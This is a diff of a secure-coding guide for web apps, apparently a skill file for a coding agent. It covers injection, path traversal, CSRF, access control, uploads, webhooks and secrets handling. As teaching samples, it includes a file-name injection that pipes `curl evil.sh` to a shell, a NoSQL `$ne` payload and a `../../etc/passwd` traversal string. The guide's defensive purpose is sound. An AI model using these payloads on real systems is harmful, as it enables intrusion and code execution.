@@ -1,6 +1,6 @@
 ---
 name: security-and-hardening
-description: Hardens code against vulnerabilities. Use when handling user input, authentication, data storage, or external integrations. Use when building any feature that accepts untrusted data, manages user sessions, or interacts with third-party services. Use when choosing encryption or planning a post-quantum migration, or when a production bundle could expose secrets or source maps.
+description: Hardens code against vulnerabilities and reviews it for exploitable flaws. Use when handling user input, authentication and login, sessions, authorization, secrets, data storage, or external integrations that accept untrusted data. Use when fixing or auditing injection, XSS, CSRF, IDOR (users reaching other users' data), SSRF, path traversal, CORS, JWT, webhook signatures, brute-force rate limiting, or password storage, when a secret or API key leaks, when dependencies have known CVEs, or when an LLM feature faces prompt injection. Use when threat modeling, choosing encryption or planning a post-quantum migration, or when a production bundle could expose secrets or source maps.
 ---
 
 # Security and Hardening
@@ -12,11 +12,12 @@ Security-first development practices for web applications. Treat every external 
 ## When to Use
 
 - Building anything that accepts user input
-- Implementing authentication or authorization
+- Implementing authentication, sessions, or authorization
 - Storing or transmitting sensitive data
 - Integrating with external APIs or services
 - Adding file uploads, webhooks, or callbacks
 - Handling payment or PII data
+- Reviewing code for vulnerabilities, fixing a reported one, or responding to a leaked secret
 - Choosing, upgrading, or inventorying cryptography (TLS, signing, encryption at rest), including post-quantum migration
 - Shipping client-side bundles, source maps, or debug tooling to production
 
@@ -37,9 +38,10 @@ Controls bolted on without a threat model are guesses. Before hardening, spend f
 | **D**enial of service | Can it be overwhelmed? | Rate limiting, input size caps, timeouts |
 | **E**levation of privilege | Can a user gain rights they shouldn't? | Authorization checks, least privilege |
 
-4. **Write abuse cases next to use cases.** For each feature, ask "how would I misuse this?" — then make that your first test.
+4. **Write abuse cases next to use cases.** For each feature, ask "how would I misuse this?", then make that your first test (example under Broken Access Control).
+5. **Prove it locally, and only locally.** Reproduce a suspected vulnerability as a failing test or a request against your local or test environment, fix it, and keep the test. Never aim exploits, scanners, or load at production or third-party systems without written authorization for that target.
 
-If you can't name the trust boundaries for a feature, you're not ready to secure it. This is OWASP **A04: Insecure Design** — most breaches begin in design, not code.
+If you can't name the trust boundaries for a feature, you're not ready to secure it. This is OWASP **A06:2025 Insecure Design**: most breaches begin in design, not code.
 
 ## The Three-Tier Boundary System
 
@@ -49,9 +51,10 @@ If you can't name the trust boundaries for a feature, you're not ready to secure
 - **Parameterize all database queries** — never concatenate user input into SQL
 - **Encode output** to prevent XSS (use framework auto-escaping, don't bypass it)
 - **Use HTTPS** for all external communication
-- **Hash passwords** with bcrypt/scrypt/argon2 (never store plaintext)
+- **Hash passwords** with Argon2id (scrypt, or bcrypt for existing hashes); never store plaintext
 - **Set security headers** (CSP, HSTS, X-Frame-Options, X-Content-Type-Options)
-- **Use httpOnly, secure, sameSite cookies** for sessions
+- **Use httpOnly, secure, sameSite cookies** for sessions, and reject cross-site state-changing requests (CSRF)
+- **Write only allowlisted fields**: never pass a request body straight into a create or update (mass assignment)
 - **Run the detected package manager's native audit** against the committed lockfile before every release
 
 ### Ask First (Requires Human Approval)
@@ -72,13 +75,14 @@ If you can't name the trust boundaries for a feature, you're not ready to secure
 - **Never trust client-side validation** as a security boundary
 - **Never disable security headers** for convenience
 - **Never use `eval()` or `innerHTML`** with user-provided data
+- **Never build file paths or shell commands** from user input without the checks below
 - **Never store sessions in client-accessible storage** (localStorage for auth tokens)
 - **Never expose stack traces** or internal error details to users
 - **Never treat hidden client code as a control** (DevTools blocking, obfuscation): the browser is attacker-controlled
 
 ## OWASP Top 10 Prevention Patterns
 
-These are prevention patterns, not a ranking. For the 2021 ordering, see the quick-reference table in `references/security-checklist.md`.
+These are prevention patterns, not a ranking. For the OWASP Top 10:2025 numbering, see the quick-reference table in `references/security-checklist.md`.
 
 ### Injection (SQL, NoSQL, OS Command)
 
@@ -86,36 +90,94 @@ These are prevention patterns, not a ranking. For the 2021 ordering, see the qui
 // BAD: SQL injection via string concatenation
 const query = `SELECT * FROM users WHERE id = '${userId}'`;
 
-// GOOD: Parameterized query
+// GOOD: Parameterized query, or an ORM with parameterized input
 const user = await db.query('SELECT * FROM users WHERE id = $1', [userId]);
-
-// GOOD: ORM with parameterized input
 const user = await prisma.user.findUnique({ where: { id: userId } });
+
+// BAD: NoSQL operator injection; {"email": {"$ne": null}} matches the first user
+await users.findOne({ email: req.body.email });
+// GOOD: validate the type first, so operators never reach the query
+const { email } = z.object({ email: z.email() }).parse(req.body);
+
+// BAD: a shell parses the string, so a file named `x.png; curl evil.sh | sh` runs a command
+exec(`magick ${file} -resize 200x200 out.png`);
+// GOOD: no shell; arguments go in an array (generate file names server-side so none starts with '-')
+execFile('magick', [file, '-resize', '200x200', 'out.png']);
 ```
+
+### Path Traversal
+
+```typescript
+// BAD: a name of '../../etc/passwd' (or %2F-encoded) resolves outside the folder
+res.sendFile(path.join(UPLOAD_DIR, req.params.name));
+
+// GOOD: resolve, then require the result to stay inside the folder
+function resolveInside(root: string, name: string): string {
+  const target = path.resolve(root, name);
+  const rel = path.relative(root, target);
+  if (rel === '' || rel === '..' || rel.startsWith(`..${path.sep}`) || path.isAbsolute(rel)) {
+    throw new ValidationError('path escapes the folder');
+  }
+  return target;
+}
+```
+
+A `startsWith(UPLOAD_DIR)` check is not enough: `/srv/uploads2` passes it. Better still, store files under generated IDs so no client-supplied name reaches a path; Express's `res.sendFile(name, { root })` also rejects `..`.
 
 ### Broken Authentication
 
 ```typescript
-// Password hashing
-import { hash, compare } from 'bcrypt';
-
-const SALT_ROUNDS = 12;
-const hashedPassword = await hash(plaintext, SALT_ROUNDS);
-const isValid = await compare(plaintext, hashedPassword);
+// Password hashing: Argon2id with the library's defaults
+import argon2 from 'argon2';
+const hash = await argon2.hash(plaintext);
+const isValid = await argon2.verify(hash, plaintext);
 
 // Session management
 app.use(session({
   secret: process.env.SESSION_SECRET,  // From environment, not code
+  store: sessionStore,                 // Shared store (e.g., Redis); the default MemoryStore is for development
   resave: false,
   saveUninitialized: false,
-  cookie: {
-    httpOnly: true,     // Not accessible via JavaScript
-    secure: true,       // HTTPS only
-    sameSite: 'lax',    // CSRF protection
-    maxAge: 24 * 60 * 60 * 1000,  // 24 hours
-  },
+  // httpOnly: no JS access; secure: HTTPS only (behind a proxy, set `trust proxy`; see Rate Limiting);
+  // sameSite 'lax' limits cross-site sending but is not a full CSRF defense (see below)
+  cookie: { httpOnly: true, secure: true, sameSite: 'lax', maxAge: 24 * 60 * 60 * 1000 },
 }));
+
+app.post('/login', async (req, res, next) => {
+  const user = await verifyCredentials(req.body);
+  if (!user) return res.status(401).json({ error: { code: 'INVALID_CREDENTIALS' } });
+  // New session ID at login: a pre-login ID an attacker planted becomes useless (session fixation)
+  req.session.regenerate((err) => {
+    if (err) return next(err);
+    req.session.userId = user.id;
+    res.sendStatus(204);
+  });
+});
+// Logout: req.session.destroy() ends the session on the server, not just in the browser
 ```
+
+- **bcrypt** is fine for existing hashes, but it ignores everything after 72 bytes: two passwords sharing those bytes verify the same. Cap the length or rehash to Argon2id at the next login.
+- **Bearer tokens (JWT):** pin the algorithm and check issuer and audience, e.g. `jwtVerify(token, key, { algorithms: ['ES256'], issuer, audience })` with `jose`. A token minted for another service must not work on yours.
+
+### Cross-Site Request Forgery (CSRF)
+
+Browsers attach cookies to requests other sites trigger. `SameSite=Lax` stops most of them but still sends cookies on top-level GET navigations and on requests from sibling subdomains, which count as the same site. For cookie-authenticated apps, never change state on GET, and reject cross-site state-changing requests:
+
+```typescript
+const SAFE_METHODS = new Set(['GET', 'HEAD', 'OPTIONS']);
+
+function rejectCrossSite(req, res, next) {
+  if (SAFE_METHODS.has(req.method)) return next();
+  const site = req.get('sec-fetch-site');             // sent by current browsers
+  const allowed = site
+    ? site === 'same-origin' || site === 'none'
+    : req.get('origin') === process.env.APP_ORIGIN;   // older browsers: compare Origin
+  if (!allowed) return res.status(403).json({ error: { code: 'CROSS_SITE_REQUEST' } });
+  return next();
+}
+```
+
+This also rejects requests with neither header; non-browser clients should authenticate with tokens, not cookies. Frameworks with built-in CSRF protection (Django, Rails, Laravel) already cover this: keep it enabled.
 
 ### Cross-Site Scripting (XSS)
 
@@ -123,7 +185,7 @@ app.use(session({
 // BAD: Rendering user input as HTML
 element.innerHTML = userInput;
 
-// GOOD: Use framework auto-escaping (React does this by default)
+// GOOD: Use framework auto-escaping (React escapes text and, since React 19, blocks javascript: URLs)
 return <div>{userInput}</div>;
 
 // If you MUST render HTML, sanitize first
@@ -133,56 +195,70 @@ const clean = DOMPurify.sanitize(userInput);
 
 ### Broken Access Control
 
+Check ownership in the same query that reads or writes, and accept only the fields the client may set:
+
 ```typescript
-// Always check authorization, not just authentication
+const UpdateTaskSchema = z.strictObject({   // unknown keys such as ownerId are rejected
+  title: z.string().trim().min(1).max(200),
+  done: z.boolean(),
+}).partial();
+
 app.patch('/api/tasks/:id', authenticate, async (req, res) => {
-  const task = await taskService.findById(req.params.id);
+  const input = UpdateTaskSchema.safeParse(req.body);
+  if (!input.success) return res.status(422).json({ error: { code: 'VALIDATION_ERROR', details: z.flattenError(input.error) } });
+  // Scope the write to the owner: someone else's task and a missing task get the same 404,
+  // so IDs can't be probed, and nothing can change between a check and the update
+  const { count } = await prisma.task.updateMany({
+    where: { id: req.params.id, ownerId: req.user.id },
+    data: input.data,
+  });
+  if (count === 0) return res.status(404).json({ error: { code: 'NOT_FOUND', message: 'Task not found' } });
+  return res.json(await prisma.task.findUnique({ where: { id: req.params.id } }));
+});
+```
 
-  // Check that the authenticated user owns this resource
-  if (task.ownerId !== req.user.id) {
-    return res.status(403).json({
-      error: { code: 'FORBIDDEN', message: 'Not authorized to modify this task' }
-    });
-  }
+Write the abuse cases as tests before the fix (see `test-driven-development`):
 
-  // Proceed with update
-  const updated = await taskService.update(req.params.id, req.body);
-  return res.json(updated);
+```typescript
+it("returns 404 when Bob updates Alice's task, and leaves it unchanged", async () => {
+  const res = await request(app).patch(`/api/tasks/${aliceTask.id}`).set(authAs(bob)).send({ title: 'pwned' });
+  expect(res.status).toBe(404);
+  expect(await prisma.task.findUnique({ where: { id: aliceTask.id } })).toMatchObject({ title: aliceTask.title });
+});
+
+it('rejects fields the client may not set', async () => {
+  const res = await request(app).patch(`/api/tasks/${aliceTask.id}`).set(authAs(alice)).send({ ownerId: bob.id });
+  expect(res.status).toBe(422);
 });
 ```
 
 ### Security Misconfiguration
 
 ```typescript
-// Security headers (use helmet for Express)
+// Security headers (helmet for Express); custom directives merge with helmet's defaults
 import helmet from 'helmet';
-app.use(helmet());
-
-// Content Security Policy
-app.use(helmet.contentSecurityPolicy({
-  directives: {
-    defaultSrc: ["'self'"],
-    scriptSrc: ["'self'"],
-    styleSrc: ["'self'", "'unsafe-inline'"],  // Tighten if possible
-    imgSrc: ["'self'", 'data:', 'https:'],
-    connectSrc: ["'self'"],
+app.use(helmet({
+  contentSecurityPolicy: {
+    directives: { scriptSrc: ["'self'"], imgSrc: ["'self'", 'data:', 'https:'], connectSrc: ["'self'"] },
   },
 }));
 
-// CORS — restrict to known origins
+// CORS: an explicit list of origins. Never reflect the request's Origin (`origin: true`)
+// or match by suffix while allowing credentials: any site could read authenticated responses
 app.use(cors({
   origin: process.env.ALLOWED_ORIGINS?.split(',') || 'http://localhost:3000',
   credentials: true,
 }));
 ```
 
+Having no CORS configuration at all is the safe default: browsers then block cross-origin reads.
+
 ### Sensitive Data Exposure
 
 ```typescript
-// Never return sensitive fields in API responses
-function sanitizeUser(user: UserRecord): PublicUser {
-  const { passwordHash, resetToken, ...publicFields } = user;
-  return publicFields;
+// Build responses from an allowlist: a column added later stays private by default
+function toPublicUser(user: UserRecord): PublicUser {
+  return { id: user.id, name: user.name, avatarUrl: user.avatarUrl };
 }
 
 // Use environment variables for secrets
@@ -221,7 +297,7 @@ await fetch(await assertSafeUrl(req.body.webhookUrl), { redirect: 'error' });
 
 The `range() !== 'unicast'` check covers loopback, link-local `169.254.169.254` (cloud metadata, the #1 SSRF target), private, and unique-local ranges across IPv4 and IPv6.
 
-**Caveat — this still has a TOCTOU gap.** `fetch` resolves DNS again after the check, so an attacker using a short-TTL record can rebind to an internal IP between validation and connection. For high-risk surfaces, resolve once and connect to the pinned IP, or put a filtering agent in front (`request-filtering-agent` / `ssrf-req-filter`).
+**Caveat — this still has a TOCTOU gap.** `fetch` resolves DNS again after the check, so an attacker using a short-TTL record can rebind to an internal IP between validation and connection. When destinations are customer-chosen (no host allowlist) or the surface is high-risk, also check the address actually dialed, with an undici `Agent` whose `connect.lookup` rejects non-unicast IPs: code and pitfalls in `references/security-checklist.md` → Server-Side Requests. `request-filtering-agent` and `ssrf-req-filter` protect `http.Agent` clients (axios, node-fetch), not the built-in `fetch`.
 
 ## Input Validation Patterns
 
@@ -230,77 +306,45 @@ The `range() !== 'unicast'` check covers loopback, link-local `169.254.169.254` 
 ```typescript
 import { z } from 'zod';
 
-const CreateTaskSchema = z.object({
-  title: z.string().min(1).max(200).trim(),
+const CreateTaskSchema = z.object({  // unknown keys are stripped; z.strictObject rejects them
+  title: z.string().trim().min(1).max(200),  // trim first, or '   ' passes min(1) and becomes ''
   description: z.string().max(2000).optional(),
   priority: z.enum(['low', 'medium', 'high']).default('medium'),
-  dueDate: z.string().datetime().optional(),
-});
-
-// Validate at the route handler
-app.post('/api/tasks', async (req, res) => {
-  const result = CreateTaskSchema.safeParse(req.body);
-  if (!result.success) {
-    return res.status(422).json({
-      error: {
-        code: 'VALIDATION_ERROR',
-        message: 'Invalid input',
-        details: result.error.flatten(),
-      },
-    });
-  }
-  // result.data is now typed and validated
-  const task = await taskService.create(result.data);
-  return res.status(201).json(task);
+  dueDate: z.iso.datetime().optional(),
 });
 ```
+
+Call `safeParse` in the route handler and answer failures with 422, as in the Broken Access Control example; only `result.data` reaches the service layer.
 
 ### File Upload Safety
 
 ```typescript
-// Restrict file types and sizes
-const ALLOWED_TYPES = ['image/jpeg', 'image/png', 'image/webp'];
-const MAX_SIZE = 5 * 1024 * 1024; // 5MB
+import multer from 'multer';
+import { fileTypeFromBuffer } from 'file-type';
 
-function validateUpload(file: UploadedFile) {
-  if (!ALLOWED_TYPES.includes(file.mimetype)) {
-    throw new ValidationError('File type not allowed');
-  }
-  if (file.size > MAX_SIZE) {
-    throw new ValidationError('File too large (max 5MB)');
-  }
-  // Don't trust the file extension — check magic bytes if critical
+// Enforce the size limit while the upload streams, not after it is buffered
+const upload = multer({ storage: multer.memoryStorage(), limits: { fileSize: 5 * 1024 * 1024, files: 1 } });
+const ALLOWED_TYPES = new Set(['image/jpeg', 'image/png', 'image/webp']); // no SVG: it can carry script
+
+async function storeUpload(file: Express.Multer.File): Promise<string> {
+  // file.mimetype and file.originalname come from the client; check the bytes instead
+  const type = await fileTypeFromBuffer(file.buffer);
+  if (!type || !ALLOWED_TYPES.has(type.mime)) throw new ValidationError('File type not allowed');
+  const key = `${randomUUID()}.${type.ext}`; // never reuse the client's file name
+  await storage.put(key, file.buffer);        // outside the web root
+  return key;
 }
 ```
 
-## Triaging Dependency Audit Results
+Serve uploads with the stored type, `X-Content-Type-Options: nosniff`, and `Content-Disposition: attachment` for anything you don't render inline.
 
-Package-manager audits report known advisories; they do not prove a package is trustworthy or that vulnerable code is reachable. Use this decision tree:
+### Inbound Webhooks
 
-```
-The native package-manager audit reports a vulnerability
-├── Severity: critical or high
-│   ├── Is the vulnerable code reachable in runtime, build, test, or deployment paths?
-│   │   ├── YES --> Fix immediately (update, patch, or replace the dependency)
-│   │   └── NO (confirmed unused across those paths) --> Fix soon, but not a blocker
-│   └── Is a fix available?
-│       ├── YES --> Update to the patched version
-│       └── NO --> Check for workarounds, consider replacing the dependency, or add to allowlist with a review date
-├── Severity: moderate
-│   ├── Reachable in production? --> Fix in the next release cycle
-│   └── Dev-only? --> Fix when convenient, track in backlog
-└── Severity: low
-    └── Track and fix during regular dependency updates
-```
+Anyone can POST to a webhook URL. Verify the sender's signature over the raw body before parsing, compare in constant time (`timingSafeEqual`), reject stale timestamps so a captured request can't be replayed, and process each event ID once. Prefer the provider's SDK helper (e.g., Stripe's `constructEvent`); a generic HMAC handler is in `references/security-checklist.md` → Inbound Webhooks.
 
-**Key questions:**
-- Is the vulnerable function actually called in your code path?
-- Is the dependency a runtime dependency or dev-only?
-- Is the vulnerability exploitable given your deployment context (e.g., a server-side vulnerability in a client-only app)?
+## Dependency Audits and Supply Chain
 
-When you defer a fix, document the reason and set a review date.
-
-### Supply-Chain Hygiene
+Package-manager audits report known advisories; they do not prove a package is trustworthy or that vulnerable code is reachable. Triage each finding by severity, reachability (runtime, build, test, or deployment paths), and fix availability with the decision tree in `references/security-checklist.md` → Dependency Security. When you defer a fix, document the reason and set a review date.
 
 Do not assume npm or treat the nearest manifest as the install root. Apply this order:
 
@@ -311,48 +355,36 @@ Audits only find known advisories; they do not catch a newly malicious or typosq
 
 - **Never apply forced audit remediation automatically** (`npm audit fix --force` or equivalent). Preview the remediation, read changelogs, and test each resulting upgrade; forced fixes may cross declared dependency ranges.
 - **Verify registry signatures and provenance where supported** (`npm audit signatures`, `pnpm audit signatures`) and treat absence as a signal to investigate, not automatic proof of compromise.
-- **Review new dependencies, lockfile diffs, and script-policy changes together** — ownership, maintenance, release age, provenance, transitive graph, and typosquats such as `cross-env` vs `crossenv` (OWASP **A06**, **LLM03**).
+- **Review new dependencies, lockfile diffs, and script-policy changes together** — ownership, maintenance, release age, provenance, transitive graph, and typosquats such as `cross-env` vs `crossenv` (OWASP **A03:2025**, **LLM03**).
 
 ## Rate Limiting
 
 ```typescript
 import rateLimit from 'express-rate-limit';
+// Number of proxies in front of the app. Never `true`: clients could then spoof X-Forwarded-For
+app.set('trust proxy', 1);
 
-// General API rate limit
-app.use('/api/', rateLimit({
-  windowMs: 15 * 60 * 1000, // 15 minutes
-  max: 100,                   // 100 requests per window
-  standardHeaders: true,
-  legacyHeaders: false,
-}));
-
-// Stricter limit for auth endpoints
-app.use('/api/auth/', rateLimit({
-  windowMs: 15 * 60 * 1000,
-  max: 10,  // 10 attempts per 15 minutes
-}));
+app.use('/api/', rateLimit({ windowMs: 15 * 60 * 1000, limit: 100, standardHeaders: 'draft-8', legacyHeaders: false }));
+app.use('/api/auth/', rateLimit({ windowMs: 15 * 60 * 1000, limit: 10 })); // stricter for auth
 ```
+
+- Without `trust proxy`, every client behind the load balancer shares one counter, so ten logins lock everyone out. Per-IP limits don't stop credential stuffing spread across many IPs: also count failures per account, and answer with delays or step-up (MFA, CAPTCHA) rather than a hard lockout an attacker can trigger.
+- Use a shared store (e.g., Redis) when more than one instance serves traffic.
 
 ## Secrets Management
 
-```
-.env files:
-  ├── .env.example  → Committed (template with placeholder values)
-  ├── .env          → NOT committed (contains real secrets)
-  └── .env.local    → NOT committed (local overrides)
+Commit `.env.example` with placeholder values; never commit `.env`, `.env.local`, `.env.production`, or key files. Patterns like `.env` and `.env.*.local` miss `.env.production`, so ignore the whole family:
 
-.gitignore must include:
-  .env
-  .env.local
-  .env.*.local
-  *.pem
-  *.key
+```
+.env*
+!.env.example
+*.pem
+*.key
 ```
 
-**Always check before committing:**
+**Always check before committing:** run a secret scanner (gitleaks, trufflehog, or your Git host's push protection) in pre-commit and CI. The quick manual check below only catches obvious names:
 ```bash
-# Check for accidentally staged secrets
-git diff --cached | grep -i "password\|secret\|api_key\|token"
+git diff --cached | grep -iE 'password|secret|api_key|token'
 ```
 
 **If a secret is ever committed, rotate it.** Deleting the line or rewriting history is not enough — assume it's compromised the moment it reaches a remote. Revoke and reissue the key first, then purge it from history.
@@ -405,52 +437,9 @@ await runAllowlistedAction(intent.action, intent.params);
 container.textContent = await llm.reply(userMessage);
 ```
 
-## Security Review Checklist
-
-```markdown
-### Authentication
-- [ ] Passwords hashed with bcrypt/scrypt/argon2 (salt rounds ≥ 12)
-- [ ] Session tokens are httpOnly, secure, sameSite
-- [ ] Login has rate limiting
-- [ ] Password reset tokens expire
-
-### Authorization
-- [ ] Every endpoint checks user permissions
-- [ ] Users can only access their own resources
-- [ ] Admin actions require admin role verification
-
-### Input
-- [ ] All user input validated at the boundary
-- [ ] SQL queries are parameterized
-- [ ] HTML output is encoded/escaped
-- [ ] Server-side URL fetches are allowlisted (no SSRF to internal services)
-
-### Data
-- [ ] No secrets in code or version control
-- [ ] Sensitive fields excluded from API responses
-- [ ] PII encrypted at rest (if applicable)
-- [ ] Public-key crypto inventoried; long-lived data behind hybrid PQC; algorithms versioned server-side
-
-### Infrastructure
-- [ ] Security headers configured (CSP, HSTS, etc.)
-- [ ] CORS restricted to known origins
-- [ ] Dependencies audited for vulnerabilities
-- [ ] Error messages don't expose internals
-- [ ] No secrets or publicly served source maps in production bundles
-
-### Supply Chain
-- [ ] One authoritative lockfile committed; CI uses that manager's frozen/immutable install
-- [ ] Native audit triaged by reachability and fix risk; dependency install scripts blocked unless explicitly approved
-- [ ] New dependencies reviewed (ownership, provenance, release age, transitive graph)
-
-### AI / LLM (if used)
-- [ ] Model output treated as untrusted (no eval/SQL/innerHTML/shell)
-- [ ] Secrets and other users' data kept out of prompts
-- [ ] Tool/agent permissions scoped; destructive actions require confirmation
-```
 ## See Also
 
-For detailed security checklists and pre-commit verification steps, see `references/security-checklist.md`.
+The full review checklist (authentication, authorization, CSRF, input, data, infrastructure, supply chain, AI/LLM), pre-commit checks, and the OWASP quick-reference tables are in `references/security-checklist.md`.
 
 ## Common Rationalizations
 
@@ -466,14 +455,20 @@ For detailed security checklists and pre-commit verification steps, see `referen
 | "The audit passed, so the dependency is safe" | Audits match known advisories. They do not detect a newly malicious package or make unreviewed install scripts safe to execute. |
 | "Quantum computers are years away" | Traffic recorded today gets decrypted when they arrive. Data that must stay secret past that point is already exposed — migrate key exchange now. |
 | "We'll block DevTools and obfuscate the JS so attackers can't find bugs" | Attackers don't need your browser; `curl` or a proxy reads every byte you send. A flaw that's only safe while hidden is already exploitable — fix it on the server. |
+| "SameSite cookies already stop CSRF" | `Lax` still sends cookies on top-level GETs and from sibling subdomains. Check the request's origin on every state change. |
+| "It needs a login, so the risk is low" | With open sign-up, anyone has a login. Rate a flaw by what an ordinary account can reach. |
+| "I'll confirm the exploit against production to be sure" | Prove it locally or in a test environment you are authorized to use. Attacking live systems causes outages and legal exposure. |
 
 ## Red Flags
 
-- User input passed directly to database queries, shell commands, or HTML rendering
-- Secrets in source code or commit history
-- API endpoints without authentication or authorization checks
-- Missing CORS configuration or wildcard (`*`) origins
-- No rate limiting on authentication endpoints
+- User input passed directly to database queries, shell commands (`exec` with a template string), file paths, or HTML rendering
+- A request body passed straight into a create or update, or responses built by deleting fields instead of picking them
+- Secrets in source code or commit history, or `.env.production` not covered by `.gitignore`
+- API endpoints without authentication or authorization checks, or an ownership check separate from the query
+- CORS that reflects any request `Origin`, allows `null`, or matches origins by suffix while allowing credentials
+- Cookie-authenticated state changes without a cross-site check, state changes on GET, or no new session ID at login
+- No rate limiting on authentication endpoints, or `trust proxy` set to `true`
+- Webhook handlers that parse the body before verifying its signature
 - Stack traces or internal errors exposed to users
 - Dependencies with known critical vulnerabilities, competing lockfiles at one installation boundary, non-reproducible installs, or blanket-approved scripts
 - Server fetches user-supplied URLs without an allowlist (SSRF)
@@ -481,19 +476,24 @@ For detailed security checklists and pre-commit verification steps, see `referen
 - Secrets, PII, or the full system prompt placed inside an LLM context window
 - Public-key algorithms hard-coded with no version tag or migration path, or homegrown cryptography
 - DevTools blocking or obfuscation presented as a security control; secrets or public source maps in production bundles
+- Exploits, scanners, or load tests pointed at systems no one authorized you to test
 
 ## Verification
 
 After implementing security-relevant code:
 
+- [ ] Abuse-case tests exist and pass: cross-user access returns 404, unknown fields are rejected, whitespace-only and oversized input fails
 - [ ] The native audit has no unmitigated reachable critical/high findings; CI preserves the authoritative lockfile and blocks unreviewed dependency scripts
-- [ ] No secrets in source code or git history
+- [ ] No secrets in source code or git history (a secret scanner ran)
 - [ ] All user input validated at system boundaries
 - [ ] Authentication and authorization checked on every protected endpoint
-- [ ] Security headers present in response (check with browser DevTools)
+- [ ] Cookie-authenticated state changes reject cross-site requests, and the session ID changes at login
+- [ ] Security headers present in the response (`curl -sI https://<app>` shows CSP, HSTS, X-Content-Type-Options)
 - [ ] Error responses don't expose internal details
-- [ ] Rate limiting active on auth endpoints
+- [ ] Rate limiting active on auth endpoints, keyed on the real client IP
 - [ ] Server-side URL fetches validated against an allowlist (no SSRF)
+- [ ] Inbound webhooks verify a signature over the raw body and reject stale timestamps
 - [ ] LLM/model output validated and encoded before use (if AI features present)
 - [ ] TLS negotiates a hybrid PQC group where the stack supports it, with a classical fallback (commands in `references/security-checklist.md`)
 - [ ] Production build contains no secrets, and no `*.map` file is publicly reachable
+- [ ] Every exploit or scan ran only against local or authorized test environments
